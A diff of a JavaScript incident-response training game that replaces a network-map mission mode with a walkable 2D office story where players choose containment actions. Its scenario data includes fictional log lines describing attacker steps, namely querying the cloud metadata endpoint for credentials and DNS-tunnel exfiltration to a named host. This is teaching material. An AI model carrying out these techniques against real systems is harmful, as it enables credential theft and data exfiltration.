+        targetStation: 'AWSIAM',
+        speaker: 'DEVON BROOKS // AWSIAM CONSOLE',
+        portrait: 'devon',
+        text: 'I see the compromised IAM user spinning up unauthorized S3 GetObject requests across our customer bucket.',
+        log: 'AWSIAM // Key AKIAIOSFODNN7EXAMPLE status: ACTIVE // S3 ListBuckets burst',
+        choices: [
+          { label: '1. Deactivate the access key, remove the inline Admin policy, and rotate credentials.', correct: true, reply: 'Key revoked! Wait—18 GB of S3 data is still streaming out through EDGEFW!' },
+          { label: '2. Delete the entire AWS production account.', correct: false, reply: 'That takes down every customer service! Integrity dropped 15%.' }
+        ]
       },
       {
-        speaker: 'DEVON BROOKS // CLOUD OPS',
-        radio: 'Egress is blocked! Now I need to quarantine WEB01 where that exposed environment file was sitting before we rotate secrets.',
-        objective: 'Quarantine WEB01 to isolate the exposed cloud environment host.',
-        targetNode: 'WEB01',
-        requiredAction: 'quarantine',
-        hintTab: 'siem',
-        logs: {
-          siem: [{ ts: '17:06:04', text: 'ALERT: Unauthorized read of /var/www/.env credentials file on WEB01', crit: true, clue: true }],
-          proc: [{ ts: '17:06:05', text: 'WEB01 // PID 7310 curl metadata endpoint 169.254.169.254', crit: true }],
-          net: [{ ts: '17:06:01', text: 'MAILGW // Relay nominal', crit: false }],
-          cloud: [{ ts: '17:06:02', text: 'AWSIAM // Compromised key status: INACTIVE', crit: false }]
-        }
+        quest: 'Sprint down to EDGEFW in the Server Vault to stop the S3 transfer.',
+        targetStation: 'EDGEFW',
+        speaker: 'DEVON BROOKS // EDGEFW GATEWAY',
+        portrait: 'devon',
+        text: 'An external mirror server at 45.33.22.11 is pulling 1.2 Gbps through our cloud transit gateway.',
+        log: 'EDGEFW EGRESS // 1.2 Gbps stream to 45.33.22.11',
+        choices: [
+          { label: '1. Block egress to 45.33.22.11 and enforce VPC S3 bucket endpoint policies.', correct: true, reply: 'Data stream cut! Now check WEB01 where the .env file was leaked.' },
+          { label: '2. Make all S3 buckets public so everyone can see them.', correct: false, reply: 'That makes the breach worse! Integrity dropped 15%.' }
+        ]
+      },
+      {
+        quest: 'Run up to WEB01 in the Server Vault to secure the exposed app server.',
+        targetStation: 'WEB01',
+        speaker: 'DEVON BROOKS // WEB01 HOST',
+        portrait: 'devon',
+        text: 'WEB01 still has hardcoded credentials sitting inside /var/www/.env and is querying the instance metadata service.',
+        log: 'WEB01 // curl http://169.254.169',
+        choices: [
+          { label: '1. Quarantine WEB01, purge the .env file, and migrate to IAM Roles with IMDSv2.', correct: true, reply: 'Clean cloud architecture! Head back to CISO Vance at the Command Desk.' },
+          { label: '2. Paste the new keys directly into the HTML source code.', correct: false, reply: 'Never put keys in frontend code! Integrity dropped 15%.' }
+        ]
+      },
+      {
+        quest: 'Return to CISO Vance at the Command Desk to wrap up.',
+        targetStation: 'ciso',
+        speaker: 'DIRECTOR VANCE // CISO ON DUTY',
+        portrait: 'ciso',
+        text: 'Awesome save, Devon. Which AWS service should we enable across all repositories to catch leaked keys automatically?',
+        log: 'CLOUD INCIDENT RESOLVED // ZERO BUCKETS COMPROMISED',
+        choices: [
+          { label: '1. Automated secret scanning plus AWS Secrets Manager and IAM temporary roles.', correct: true, reply: 'Zero hardcoded keys ever again. Great job today.' },
+          { label: '2. Email all passwords in a shared spreadsheet.', correct: false, reply: 'Definitely not! Integrity dropped 15%.' }
+        ]
       }
     ]
   }
 ];
-  const MISSIONS = [
-  {
-    id: 'ransomware',
-    code: 'OP // 01',
-    title: 'Ransomware Outbreak',
-    certs: ['CYSA+', 'SEC+'],
-    certLabels: ['CYSA+ CS0 004', 'SEC+ SY0 801'],
-    desc: 'A weaponized invoice macro spawned encoded PowerShell and is staging lateral SMB encryption across core servers.',
-    debrief: 'CompTIA CySA+ CS0 004 Domain 2.0 & Security+ SY0 801 Domain 4.0: Responders terminate the dropper process, quarantine lateral SMB propagation, and sever outbound C2 key exchange.',
-    steps: STORIES[0].steps
-  },
-  {
-    id: 'awsiam',
-    code: 'OP // 02',
-    title: 'AWS IAM Takeover',
-    certs: ['AWS', 'SEC+'],
-    certLabels: ['AWS CCP', 'SEC+ SY0 801'],
-    desc: 'Leaked developer access keys triggered unauthorized privilege escalation and S3 bucket staging in production cloud.',
-    debrief: 'AWS Certified Cloud Practitioner & Security+ SY0 801 Domain 3.0: Under the AWS Shared Responsibility Model, revoking compromised IAM keys and blocking unauthorized S3 egress stops cloud breaches.',
-    steps: STORIES[3].steps
-  },
-  {
-    id: 'zeroday',
-    code: 'OP // 03',
-    title: 'Zero Day Edge Exploit',
-    certs: ['PENTEST+', 'CYSA+'],
-    certLabels: ['PENTEST+ PT0 003', 'CYSA+ CS0 004'],
-    desc: 'An unauthenticated RCE vulnerability on the public web tier dropped a reverse shell and is probing the SQL database.',
-    debrief: 'CompTIA PenTest+ PT0 003 Domain 3.0 & CySA+ CS0 004 Domain 1.0: Killing the reverse shell process, quarantining the database, and blocking C2 callbacks stops data dumping.',
-    steps: STORIES[2].steps
-  },
-  {
-    id: 'supplychain',
-    code: 'OP // 04',
-    title: 'Supply Chain Poisoning',
-    certs: ['SEC+', 'AWS'],
-    certLabels: ['SEC+ SY0 801', 'AWS CCP'],
-    desc: 'A compromised third party build package injected a backdoor beacon into internal mail and directory infrastructure.',
-    debrief: 'CompTIA Security+ SY0 801 Domain 2.0 & AWS CCP: Isolating tainted hosts, killing unsigned update binaries, and revoking harvested service tokens prevents domain wide compromise.',
-    steps: [
-      {
-        objective: 'Quarantine the mail gateway running the unsigned vendor update package.',
-        targetNode: 'MAILGW',
-        requiredAction: 'quarantine',
-        hintTab: 'siem',
-        logs: {
-          siem: [{ ts: '16:08:14', text: 'CRITICAL: SHA256 hash mismatch on vendor_patch_v4.pkg installed on MAILGW', crit: true, clue: true }],
-          proc: [{ ts: '16:08:16', text: 'MAILGW // PID 6120 updater_svc.exe unsigned binary active', crit: true }],
-          net: [{ ts: '16:08:19', text: 'MAILGW // DNS lookup updatecdn.xyznx.net', crit: true }],
-          cloud: [{ ts: '16:08:05', text: 'AWSIAM // ECR image scan passed', crit: false }]
-        }
-      },
-      {
-        objective: 'Kill the malicious updater binary executing inside the mail gateway.',
-        targetNode: 'MAILGW',
-        requiredAction: 'killproc',
-        hintTab: 'proc',
-        logs: {
-          siem: [{ ts: '16:09:01', text: 'HIGH: Memory injection attempt into lsass.exe blocked on MAILGW', crit: true }],
-          proc: [{ ts: '16:09:03', text: 'MAILGW // PID 6120 updater_svc.exe spawning rundll32.exe', crit: true, clue: true }],
-          net: [{ ts: '16:09:00', text: 'VLAN isolation active on MAILGW', crit: false }],
-          cloud: [{ ts: '16:08:50', text: 'AWSIAM // CloudFront normal', crit: false }]
-        }
-      },
-      {
-        objective: 'Revoke the service account token harvested before the mail gateway was isolated.',
-        targetNode: 'AWSIAM',
-        requiredAction: 'revokekey',
-        hintTab: 'cloud',
-        logs: {
-          siem: [{ ts: '16:10:12', text: 'ALERT: Service principal mail_relay_sync authenticated from unknown IP', crit: true }],
-          proc: [{ ts: '16:10:02', text: 'DBPROD // Checkpoint completed', crit: false }],
-          net: [{ ts: '16:10:05', text: 'EDGEFW // HTTPS session to amazonaws.com', crit: false }],
-          cloud: [{ ts: '16:10:15', text: 'CLOUDTRAIL // AssumeRole mail_relay_sync token abuse on AWSIAM', crit: true, clue: true }]
-        }
-      }
-    ]
-  },
-  {
-    id: 'oauth',
-    code: 'OP // 05',
-    title: 'OAuth Token Theft',
-    certs: ['CYSA+', 'AWS'],
-    certLabels: ['CYSA+ CS0 004', 'AWS CCP'],
-    desc: 'An adversary bypassed MFA via adversary in the middle phishing and hijacked an executive cloud SSO session token.',
-    debrief: 'CompTIA CySA+ CS0 004 Domain 3.0 & AWS CCP: Revoking active OAuth tokens, isolating mail forwarding rules, and blocking rogue SMTP streams neutralizes session hijacking.',
-    steps: STORIES[1].steps
-  },
-  {
-    id: 'insider',
-    code: 'OP // 06',
-    title: 'Insider Exfiltration',
-    certs: ['SEC+', 'PENTEST+'],
-    certLabels: ['SEC+ SY0 801', 'PENTEST+ PT0 003'],
-    desc: 'An offboarding privileged contractor is staging proprietary database records and tunneling data out via encoded DNS.',
-    debrief: 'CompTIA Security+ SY0 801 Domain 4.0 & PenTest+ PT0 003 Domain 4.0: Revoking contractor privileges, killing staging scripts, and blocking covert UDP 53 streams stops DNS tunneling.',
-    steps: [
-      {
-        objective: 'Revoke the privileged contractor credentials querying sensitive tables after hours.',
-        targetNode: 'AWSIAM',
-        requiredAction: 'revokekey',
-        hintTab: 'cloud',
-        logs: {
-          siem: [{ ts: '23:12:04', text: 'HIGH: Terminated contractor ID temp_eng09 authenticated via VPN', crit: true }],
-          proc: [{ ts: '23:12:01', text: 'WEB01 // Idle state', crit: false }],
-          net: [{ ts: '23:12:08', text: 'DBPROD // Large query executed by temp_eng09', crit: true }],
-          cloud: [{ ts: '23:12:10', text: 'CLOUDTRAIL // Privileged token temp_eng09 active past offboarding window on AWSIAM', crit: true, clue: true }]
-        }
-      },
-      {
-        objective: 'Terminate the Python DNS tunneling exfiltration script running on the database host.',
-        targetNode: 'DBPROD',
-        requiredAction: 'killproc',
-        hintTab: 'proc',
-        logs: {
-          siem: [{ ts: '23:13:15', text: 'CRITICAL: Data Loss Prevention alert on DBPROD archive staging', crit: true }],
-          proc: [{ ts: '23:13:18', text: 'DBPROD // PID 7749 python3 dnstunnel.py encoding schema_dump.zip', crit: true, clue: true }],
-          net: [{ ts: '23:13:20', text: 'DBPROD // 9,400 UDP port 53 TXT queries/min to exfil.ns1tunnel.org', crit: true }],
-          cloud: [{ ts: '23:13:05', text: 'AWSIAM // Contractor account disabled', crit: false }]
-        }
-      },
-      {
-        objective: 'Block outbound DNS tunnel traffic leaving the perimeter firewall.',
-        targetNode: 'EDGEFW',
-        requiredAction: 'blockegress',
-        hintTab: 'net',
-        logs: {
-          siem: [{ ts: '23:14:02', text: 'ALERT: High entropy DNS TXT payloads detected at edge', crit: true }],
-          proc: [{ ts: '23:13:55', text: 'MAILGW // Antispam definitions updated', crit: false }],
-          net: [{ ts: '23:14:05', text: 'EDGEFW // Unauthorized external UDP 53 stream to exfil.ns1tunnel.org', crit: true, clue: true }],
-          cloud: [{ ts: '23:13:50', text: 'AWSIAM // Audit trail locked', crit: false }]
-        }
-      }
-    ]
-  }
-];
-
-const NODES = [
-  { id: 'EDGEFW', label: 'EDGEFW', role: 'Perimeter Firewall', rx: 0.15, ry: 0.50 },
-  { id: 'WEB01',  label: 'WEB01',  role: 'Public App Tier',   rx: 0.42, ry: 0.24 },
-  { id: 'MAILGW', label: 'MAILGW', role: 'Secure Mail Relay', rx: 0.42, ry: 0.76 },
-  { id: 'ADDC01', label: 'ADDC01', role: 'Domain Controller', rx: 0.68, ry: 0.24 },
-  { id: 'DBPROD', label: 'DBPROD', role: 'Production SQL',    rx: 0.68, ry: 0.76 },
-  { id: 'AWSIAM', label: 'AWSIAM', role: 'Cloud IAM & S3',    rx: 0.88, ry: 0.50 }
-];
-
-const LINKS = [
-  ['EDGEFW', 'WEB01'],
-  ['EDGEFW', 'MAILGW'],
-  ['WEB01', 'ADDC01'],
-  ['WEB01', 'DBPROD'],
-  ['MAILGW', 'ADDC01'],
-  ['MAILGW', 'DBPROD'],
-  ['ADDC01', 'AWSIAM'],
-  ['DBPROD', 'AWSIAM']
-];
-
-let state = {
-  filter: 'ALL',
-  activeMission: null,
-  isStory: false,
-  stepIndex: 0,
+  let state = {
+  activeStory: null,
+  chapterIndex: 0,
   integrity: 100,
-  timeLeft: 120,
-  zappedCount: 0,
-  selectedNode: null,
-  activeTab: 'siem',
-  frozen: false,
-  freezeTimer: 0,
-  hintRevealed: false,
-  usedAbilities: { freeze: false, scan: false, auto: false },
+  timeLeft: 240,
   timerInterval: null,
-  enemyPackets: [],
-  explosions: [],
-  progress: JSON.parse(localStorage.getItem('coderedprogress') || '{}')
+  dialogOpen: false,
+  nearStation: null,
+  player: { x: 180, y: 260, tx: 180, ty: 260, speed: 3.6, invuln: 0 },
+  keys: {},
+  sparks: [
+    { x: 540, y: 150, vx: 0, vy: 2.3, minY: 95, maxY: 405 },
+    { x: 675, y: 380, vx: 0, vy: -2.6, minY: 95, maxY: 405 },
+    { x: 790, y: 210, vx: 0, vy: 2.8, minY: 95, maxY: 405 }
+  ],
+  progress: JSON.parse(localStorage.getItem('coderedstoryprogress') || '{}')
 };
 
+/* Office Stations You Can Walk Up To */
+const STATIONS = [
+  { id: 'siemwall', label: 'SIEM WALL',    role: 'Live Telemetry',   x: 95,  y: 145, color: '#00e5ff' },
+  { id: 'ciso',     label: 'CISO VANCE',   role: 'Command Desk',     x: 240, y: 365, color: '#ffaa00' },
+  { id: 'WEB01',    label: 'WEB01 RACK',   role: 'Public App Tier',  x: 610, y: 115, color: '#ff2a4b' },
+  { id: 'ADDC01',   label: 'ADDC01 RACK',  role: 'Domain Controller',x: 740, y: 115, color: '#ff2a4b' },
+  { id: 'DBPROD',   label: 'DBPROD RACK',  role: 'Production SQL',   x: 865, y: 245, color: '#ff2a4b' },
+  { id: 'AWSIAM',   label: 'AWSIAM RACK',  role: 'Cloud IAM & S3',   x: 740, y: 390, color: '#ffaa00' },
+  { id: 'EDGEFW',   label: 'EDGEFW RACK',  role: 'Perimeter Guard',  x: 610, y: 390, color: '#00ff88' }
+];
+
+/* Top Navigation Tabs */
 document.getElementById('navtabsbar').addEventListener('click', e => {
   if (!e.target.classList.contains('navtab')) return;
   AudioEngine.play('click');
@@ -2048,24 +1621,29 @@ document.getElementById('navtabsbar').addEventListener('click', e => {
   document.querySelectorAll('.navtab').forEach(t => t.classList.remove('active'));
   e.target.classList.add('active');
 
-  if (state.activeMission) {
-    exitToLobby();
-  }
-
-  ['tabcommand', 'tabstory', 'tabintel', 'tabmatrix', 'tabmanual'].forEach(id => {
+  ['tabcommand', 'tabintel', 'tabmatrix', 'tabmanual'].forEach(id => {
     document.getElementById(id).classList.add('hidden');
   });
   document.getElementById('tab' + view).classList.remove('hidden');
 
-  if (view === 'command') {
-    resizeCanvases();
-  }
+  if (view === 'command') resizeCanvases();
 });
 
-function renderStoryCards(containerId) {
-  const container = document.getElementById(containerId);
-  if (!container) return;
+function renderLobby() {
+  const container = document.getElementById('storygridmain');
   container.innerHTML = '';
+
+  let clearedCount = 0;
+  let sRankCount = 0;
+  STORIES.forEach(s => {
+    if (state.progress[s.id]) {
+      clearedCount++;
+      if (state.progress[s.id].rank === 'S RANK') sRankCount++;
+    }
+  });
+
+  document.getElementById('clearedstat').textContent = `${clearedCount} / ${STORIES.length}`;
+  document.getElementById('srankstat').textContent = sRankCount;
 
   STORIES.forEach(s => {
     const saved = state.progress[s.id];
@@ -2074,7 +1652,7 @@ function renderStoryCards(containerId) {
     card.innerHTML = `
       <div>
         <div class="charheader">
-          <canvas class="charavatar" width="54" height="54" data-char="${s.charId}"></canvas>
+          <canvas class="charavatar" width="56" height="56"></canvas>
           <div>
             <div class="charname">${s.charName}</div>
             <div class="charrole">${s.charRole}</div>
@@ -2083,69 +1661,13 @@ function renderStoryCards(containerId) {
         <div class="storytitle">${s.title.toUpperCase()} ${saved ? '[' + saved.rank + ']' : ''}</div>
         <div class="storydesc">${s.desc}</div>
       </div>
-      <button class="storybtn">${saved ? 'REPLAY STORY CAMPAIGN' : 'PLAY STORY CAMPAIGN'} &rarr;</button>
+      <button class="storybtn">${saved ? 'REPLAY 2D STORY MODE' : 'ENTER 2D OFFICE WORLD'} &rarr;</button>
     `;
-    card.addEventListener('click', () => startOperation(s, true));
+    card.addEventListener('click', () => startStory(s));
     container.appendChild(card);
-    const canvas = card.querySelector('canvas');
-    drawCharacterAvatar(canvas, s.charId);
+    drawCharacterAvatar(card.querySelector('canvas'), s.charId);
   });
 }
-
-function renderLobby() {
-  renderStoryCards('storygridmain');
-  renderStoryCards('storygridtab');
-
-  const grid = document.getElementById('missionsgrid');
-  grid.innerHTML = '';
-
-  let clearedCount = 0;
-  let sRankCount = 0;
-  [...STORIES, ...MISSIONS].forEach(item => {
-    if (state.progress[item.id]) {
-      clearedCount++;
-      if (state.progress[item.id].rank === 'S RANK') sRankCount++;
-    }
-  });
-
-  document.getElementById('clearedstat').textContent = `${clearedCount} / 10`;
-  document.getElementById('srankstat').textContent = sRankCount;
-
-  const filtered = state.filter === 'ALL'
-    ? MISSIONS
-    : MISSIONS.filter(m => m.certs.includes(state.filter));
-
-  filtered.forEach(m => {
-    const saved = state.progress[m.id];
-    const card = document.createElement('div');
-    card.className = 'missioncard';
-    card.innerHTML = `
-      <div>
-        <div class="mtop">
-          <span class="mcode">${m.code}</span>
-          <span class="mrank ${saved ? 'cleared' : ''}">${saved ? saved.rank + ' // ' + saved.time : 'UNCONTAINED'}</span>
-        </div>
-        <div class="mtitle">${m.title}</div>
-        <div class="mdesc">${m.desc}</div>
-        <div class="mtags">
-          ${m.certLabels.map(c => `<span class="mtag">${c}</span>`).join('')}
-        </div>
-      </div>
-      <button class="launchbtn">DEPLOY INCIDENT COMMAND &rarr;</button>
-    `;
-    card.addEventListener('click', () => startOperation(m, false));
-    grid.appendChild(card);
-  });
-}
-
-document.getElementById('filtergroup').addEventListener('click', e => {
-  if (!e.target.classList.contains('filterbtn')) return;
-  AudioEngine.play('click');
-  document.querySelectorAll('.filterbtn').forEach(b => b.classList.remove('active'));
-  e.target.classList.add('active');
-  state.filter = e.target.dataset.filter;
-  renderLobby();
-});
 
 document.getElementById('soundtoggle').addEventListener('click', e => {
   AudioEngine.sfxEnabled = !AudioEngine.sfxEnabled;
@@ -2161,75 +1683,49 @@ document.getElementById('voicetoggle').addEventListener('click', e => {
   }
 });
 
-function startOperation(opObj, isStory) {
-  AudioEngine.play('ability');
-  state.activeMission = opObj;
-  state.isStory = isStory;
-  state.stepIndex = 0;
+function startStory(story) {
+  AudioEngine.play('good');
+  state.activeStory = story;
+  state.chapterIndex = 0;
   state.integrity = 100;
-  state.timeLeft = 120;
-  state.zappedCount = 0;
-  state.selectedNode = null;
-  state.activeTab = 'siem';
-  state.frozen = false;
-  state.freezeTimer = 0;
-  state.hintRevealed = false;
-  state.usedAbilities = { freeze: false, scan: false, auto: false };
-  state.enemyPackets = [];
-  state.explosions = [];
+  state.timeLeft = 240;
+  state.dialogOpen = false;
+  state.player = { x: 170, y: 250, tx: 170, ty: 250, speed: 3.8, invuln: 0 };
 
   document.getElementById('lobbyview').classList.add('hidden');
   document.getElementById('navtabsbar').classList.add('hidden');
   document.getElementById('gameview').classList.remove('hidden');
   document.getElementById('abortbtn').classList.remove('hidden');
-  document.getElementById('defcontext').textContent = 'CONDITION 1 // ACTIVE BREACH';
-  document.getElementById('zappedlbl').textContent = '0';
+  document.getElementById('scriptoverlay').classList.add('hidden');
+  document.getElementById('defcontext').textContent = 'CONDITION 1 // LIVE BREACH';
 
-  const radioBar = document.getElementById('radiobar');
-  if (isStory) {
-    radioBar.classList.remove('hidden');
-    drawCharacterAvatar(document.getElementById('radioportrait'), opObj.charId);
-  } else {
-    radioBar.classList.add('hidden');
-  }
-
-  ['abfreeze', 'abscan', 'abauto'].forEach(bid => {
-    document.getElementById(bid).disabled = false;
-  });
-
-  setFeedback('Click moving red attacker packets to zap them, select the compromised server node, and run the matching containment command.', 'neutral');
   resizeCanvases();
-  updateMissionUI();
+  updateQuestHUD();
 
   clearInterval(state.timerInterval);
-  state.timerInterval = setInterval(tickClock, 1000);
-}
-
-function tickClock() {
-  if (state.frozen) {
-    state.freezeTimer--;
-    if (state.freezeTimer <= 0) {
-      state.frozen = false;
-      setFeedback('Packet Freeze expired. Breach clock resumed.', 'neutral');
+  state.timerInterval = setInterval(() => {
+    if (state.dialogOpen) return;
+    state.timeLeft--;
+    updateQuestHUD();
+    if (state.timeLeft <= 0 || state.integrity <= 0) {
+      endStory(false);
     }
-    updateHUD();
-    return;
-  }
-
-  state.timeLeft--;
-  updateHUD();
-
-  if (state.timeLeft <= 0 || state.integrity <= 0) {
-    endMission(false);
-  }
+  }, 1000);
 }
 
-function updateHUD() {
+function updateQuestHUD() {
+  const s = state.activeStory;
+  const ch = s.chapters[state.chapterIndex];
+
+  document.getElementById('hudtitle').textContent = `${s.charName.toUpperCase()} // ${s.title.toUpperCase()}`;
+  document.getElementById('hudphase').textContent = `${state.chapterIndex + 1} / ${s.chapters.length}`;
+  document.getElementById('objdesc').textContent = ch.quest;
+
   const mins = String(Math.floor(state.timeLeft / 60)).padStart(2, '0');
   const secs = String(state.timeLeft % 60).padStart(2, '0');
   const timerEl = document.getElementById('hudtimer');
-  timerEl.textContent = state.frozen ? `FROZEN (${state.freezeTimer}S)` : `${mins}:${secs}`;
-  timerEl.style.color = state.frozen ? 'var(--cyan)' : (state.timeLeft <= 25 ? 'var(--red)' : 'var(--amber)');
+  timerEl.textContent = `${mins}:${secs}`;
+  timerEl.style.color = state.timeLeft <= 30 ? 'var(--red)' : 'var(--amber)';
 
   const intEl = document.getElementById('hudintegrity');
   const fillEl = document.getElementById('integrityfill');
@@ -2248,115 +1744,154 @@ function updateHUD() {
   }
 }
 
-function updateMissionUI() {
-  const m = state.activeMission;
-  const step = m.steps[state.stepIndex];
-
-  document.getElementById('hudtitle').textContent = m.title.toUpperCase();
-  document.getElementById('hudphase').textContent = `${state.stepIndex + 1} / ${m.steps.length}`;
-  document.getElementById('objbadge').textContent = `STAGE ${state.stepIndex + 1} OBJECTIVE:`;
-  document.getElementById('objdesc').textContent = step.objective;
-
-  if (state.isStory && step.radio) {
-    AudioEngine.play('radio');
-    document.getElementById('radiospeakername').textContent = step.speaker;
-    document.getElementById('radioline').textContent = step.radio;
-    AudioEngine.speak(step.radio, m.pitch);
+/* Keyboard & Click-to-Walk Controls */
+window.addEventListener('keydown', e => {
+  state.keys[e.key.toLowerCase()] = true;
+  if ((e.key.toLowerCase() === 'e' || e.key === ' ') && state.activeStory && !state.dialogOpen) {
+    tryInteract();
   }
+});
 
-  updateHUD();
-  renderLogs();
-  updateSelectedNodeLabel();
-}
+window.addEventListener('keyup', e => {
+  state.keys[e.key.toLowerCase()] = false;
+});
 
-function updateSelectedNodeLabel() {
-  const lbl = document.getElementById('selectednodelbl');
-  const status = document.getElementById('nodestatuslbl');
-  if (!state.selectedNode) {
-    lbl.textContent = 'NONE SELECTED';
-    lbl.style.color = 'var(--cyan)';
-    status.textContent = 'CLICK SERVER OR RED PACKET';
-    status.style.color = 'var(--muted)';
+const officeCanvas = document.getElementById('officecanvas');
+const oCtx = officeCanvas.getContext('2d');
+
+officeCanvas.addEventListener('click', e => {
+  if (!state.activeStory || state.dialogOpen) return;
+  const rect = officeCanvas.getBoundingClientRect();
+  const scaleX = 960 / rect.width;
+  const scaleY = 490 / rect.height;
+  const clickX = (e.clientX - rect.left) * scaleX;
+  const clickY = (e.clientY - rect.top) * scaleY;
+
+  state.player.tx = Math.max(40, Math.min(920, clickX));
+  state.player.ty = Math.max(55, Math.min(445, clickY));
+
+  /* If clicked right on a nearby station, trigger interact immediately */
+  if (state.nearStation) {
+    const dist = Math.hypot(clickX - state.nearStation.x, clickY - state.nearStation.y);
+    if (dist <= 55) {
+      tryInteract();
+    }
+  }
+});
+
+document.getElementById('interactbtn').addEventListener('click', () => {
+  if (state.activeStory && !state.dialogOpen) tryInteract();
+});
+
+function tryInteract() {
+  if (!state.nearStation) {
+    AudioEngine.play('click');
     return;
   }
-  const nodeObj = NODES.find(n => n.id === state.selectedNode);
-  const currentTarget = state.activeMission.steps[state.stepIndex].targetNode;
-  lbl.textContent = `${nodeObj.id} (${nodeObj.role.toUpperCase()})`;
-  if (nodeObj.id === currentTarget) {
-    lbl.style.color = 'var(--red)';
-    status.textContent = 'ANOMALOUS TELEMETRY DETECTED';
-    status.style.color = 'var(--red)';
+
+  const ch = state.activeStory.chapters[state.chapterIndex];
+  if (state.nearStation.id === ch.targetStation) {
+    openChapterDialogue(ch);
   } else {
-    lbl.style.color = 'var(--green)';
-    status.textContent = 'BASELINE NOMINAL';
-    status.style.color = 'var(--green)';
+    AudioEngine.play('radio');
+    openInfoDialogue(state.nearStation, ch.quest);
   }
 }
 
-function renderLogs() {
-  const consoleEl = document.getElementById('logconsole');
-  const step = state.activeMission.steps[state.stepIndex];
-  const entries = step.logs[state.activeTab] || [];
+function openInfoDialogue(station, currentQuest) {
+  state.dialogOpen = true;
+  const overlay = document.getElementById('scriptoverlay');
+  overlay.classList.remove('hidden');
 
-  document.querySelectorAll('.tabbtn').forEach(btn => {
-    btn.classList.toggle('active', btn.dataset.tab === state.activeTab);
-  });
+  drawCharacterAvatar(document.getElementById('dialogportrait'), state.activeStory.charId);
+  document.getElementById('dialogspeaker').textContent = `${station.label} // ${station.role.toUpperCase()}`;
+  document.getElementById('dialogtext').textContent = `This station is standing by. Check your current objective: ${currentQuest}`;
+  document.getElementById('dialoglog').classList.add('hidden');
 
-  consoleEl.innerHTML = entries.map(item => {
-    const highlight = state.hintRevealed && item.clue ? 'hinted' : '';
-    const crit = item.crit ? 'crit' : '';
-    return `<div class="logline ${crit} ${highlight}"><span class="logts">[${item.ts}]</span>${item.text}</div>`;
-  }).join('');
+  const list = document.getElementById('choicelist');
+  list.innerHTML = '';
+  const btn = document.createElement('button');
+  btn.className = 'choicebtn';
+  btn.textContent = '1. Keep moving to the glowing yellow objective marker.';
+  btn.onclick = () => {
+    AudioEngine.play('click');
+    state.dialogOpen = false;
+    overlay.classList.add('hidden');
+  };
+  list.appendChild(btn);
 }
 
-document.getElementById('tabrow').addEventListener('click', e => {
-  if (!e.target.classList.contains('tabbtn')) return;
-  AudioEngine.play('click');
-  state.activeTab = e.target.dataset.tab;
-  renderLogs();
-});
+function openChapterDialogue(ch) {
+  state.dialogOpen = true;
+  AudioEngine.play('radio');
 
-document.querySelectorAll('.cmdbtn').forEach(btn => {
-  btn.addEventListener('click', () => {
-    if (!state.activeMission) return;
-    const action = btn.dataset.action;
-    const step = state.activeMission.steps[state.stepIndex];
+  const overlay = document.getElementById('scriptoverlay');
+  overlay.classList.remove('hidden');
 
-    if (!state.selectedNode) {
-      AudioEngine.play('bad');
-      setFeedback('NO TARGET SELECTED: Click a server node on the network map before executing a containment command.', 'bad');
-      return;
-    }
+  drawCharacterAvatar(document.getElementById('dialogportrait'), ch.portrait);
+  document.getElementById('dialogspeaker').textContent = ch.speaker;
+  document.getElementById('dialogtext').textContent = ch.text;
 
-    if (state.selectedNode === step.targetNode && action === step.requiredAction) {
-      AudioEngine.play('good');
-      state.hintRevealed = false;
-      state.stepIndex++;
+  const logEl = document.getElementById('dialoglog');
+  if (ch.log) {
+    logEl.textContent = ch.log;
+    logEl.classList.remove('hidden');
+  } else {
+    logEl.classList.add('hidden');
+  }
 
-      if (state.stepIndex >= state.activeMission.steps.length) {
-        endMission(true);
+  AudioEngine.speak(ch.text, state.activeStory.pitch);
+
+  const list = document.getElementById('choicelist');
+  list.innerHTML = '';
+
+  ch.choices.forEach(choice => {
+    const btn = document.createElement('button');
+    btn.className = 'choicebtn';
+    btn.textContent = choice.label;
+    btn.onclick = () => {
+      if (choice.correct) {
+        AudioEngine.play('good');
+        AudioEngine.speak(choice.reply, state.activeStory.pitch);
+        state.chapterIndex++;
+
+        if (state.chapterIndex >= state.activeStory.chapters.length) {
+          state.dialogOpen = false;
+          overlay.classList.add('hidden');
+          endStory(true);
+        } else {
+          document.getElementById('dialogtext').textContent = choice.reply;
+          list.innerHTML = '';
+          const nextBtn = document.createElement('button');
+          nextBtn.className = 'choicebtn';
+          nextBtn.style.borderColor = 'var(--green)';
+          nextBtn.textContent = 'CONTINUE MISSION ->';
+          nextBtn.onclick = () => {
+            AudioEngine.play('click');
+            state.dialogOpen = false;
+            overlay.classList.add('hidden');
+            updateQuestHUD();
+          };
+          list.appendChild(nextBtn);
+        }
       } else {
-        setFeedback(`CONTAINMENT VERIFIED ON ${state.selectedNode}. Advancing to Stage ${state.stepIndex + 1}.`, 'good');
-        updateMissionUI();
-      }
-    } else {
-      AudioEngine.play('bad');
-      triggerDamageEffect();
-      state.integrity = Math.max(0, state.integrity - 15);
-      updateHUD();
+        AudioEngine.play('bad');
+        triggerDamageEffect();
+        state.integrity = Math.max(0, state.integrity - 15);
+        updateQuestHUD();
+        document.getElementById('dialogtext').textContent = choice.reply;
+        AudioEngine.speak(choice.reply, 0.95);
 
-      if (state.selectedNode !== step.targetNode) {
-        setFeedback(`INCORRECT TARGET (${state.selectedNode}): That server is not the active threat vector. Network Integrity dropped 15%.`, 'bad');
-      } else {
-        setFeedback(`WRONG COUNTERMEASURE ON ${state.selectedNode}: Check the telemetry logs to see whether you need to quarantine, kill a process, block egress, or revoke a key.`, 'bad');
+        if (state.integrity <= 0) {
+          state.dialogOpen = false;
+          overlay.classList.add('hidden');
+          endStory(false);
+        }
       }
-
-      if (state.integrity <= 0) {
-        endMission(false);
-      }
-    }
+    };
+    list.appendChild(btn);
   });
-});
+}
 
 function triggerDamageEffect() {
   document.body.classList.remove('shake');
@@ -2367,51 +1902,10 @@ function triggerDamageEffect() {
   setTimeout(() => flash.classList.remove('active'), 240);
 }
 
-function setFeedback(msg, tone) {
-  const el = document.getElementById('feedbacktoast');
-  el.textContent = msg;
-  el.className = 'feedbacktoast';
-  if (tone === 'bad') el.classList.add('bad');
-  if (tone === 'good') el.classList.add('good');
-}
-
-document.getElementById('abfreeze').addEventListener('click', e => {
-  if (state.usedAbilities.freeze) return;
-  state.usedAbilities.freeze = true;
-  e.currentTarget.disabled = true;
-  AudioEngine.play('ability');
-  state.frozen = true;
-  state.freezeTimer = 10;
-  setFeedback('PACKET FREEZE DEPLOYED: Attacker packets and containment clock paused for 10 seconds.', 'good');
-  updateHUD();
-});
-
-document.getElementById('abscan').addEventListener('click', e => {
-  if (state.usedAbilities.scan) return;
